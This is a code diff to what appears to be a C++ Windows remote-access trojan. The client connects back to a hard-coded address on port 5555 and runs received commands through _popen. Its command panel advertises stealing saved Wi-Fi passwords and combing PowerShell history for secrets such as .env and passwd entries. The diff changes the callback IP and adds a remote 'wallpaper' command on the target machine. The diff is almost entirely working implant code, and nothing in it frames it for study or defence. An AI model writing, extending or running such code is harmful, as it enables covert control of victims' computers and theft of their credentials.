@@ -37,7 +37,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.24");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.32");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -85,6 +85,7 @@ int main() {
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("getip", "List all IP interfaces on the target machine");
+    addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -655,7 +656,7 @@ int main() {
 
         fclose(f);
 
-        string header = "[+] PowerShell History (" + to_string(total) + " lines, "
+        string header = "\n[+] PowerShell History (" + to_string(total) + " lines, "
                         + to_string(hits) + " hits)\r\n"
                         + "----------------------------------------\r\n";
 
@@ -686,6 +687,35 @@ int main() {
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue;
             }
+        }
+
+        if (cleanCommand.rfind("wallpaper", 0) == 0) {
+            std::string pathToNewWallpaper = "";
+            string prompt = returnPrompt();
+            string eMsg = "[-] usage is: wallpaper <pathToNewImage>\r\n";
+
+            if (cleanCommand.length() > 10) {
+                pathToNewWallpaper = cleanCommand.substr(10);
+            } 
+            
+            else {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            int eCode = SystemParametersInfoA(SPI_SETDESKWALLPAPER, 0, const_cast<char*>(pathToNewWallpaper.c_str()), SPIF_UPDATEINIFILE | SPIF_SENDCHANGE);
+            if (eCode == 0) {
+                eMsg = "[-] failed to set the new wallpaper from path: " + pathToNewWallpaper + "\r\n";
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            eMsg = "[+] wallpaper successfully set on target machine\r\n";
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;            
         }
 
         FILE* pipe = _popen(commandBuffer, "r");
@@ -774,6 +804,7 @@ string returnCommandPannel() {
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
     addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("getip", "List all IP interfaces on the target machine");
+    addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
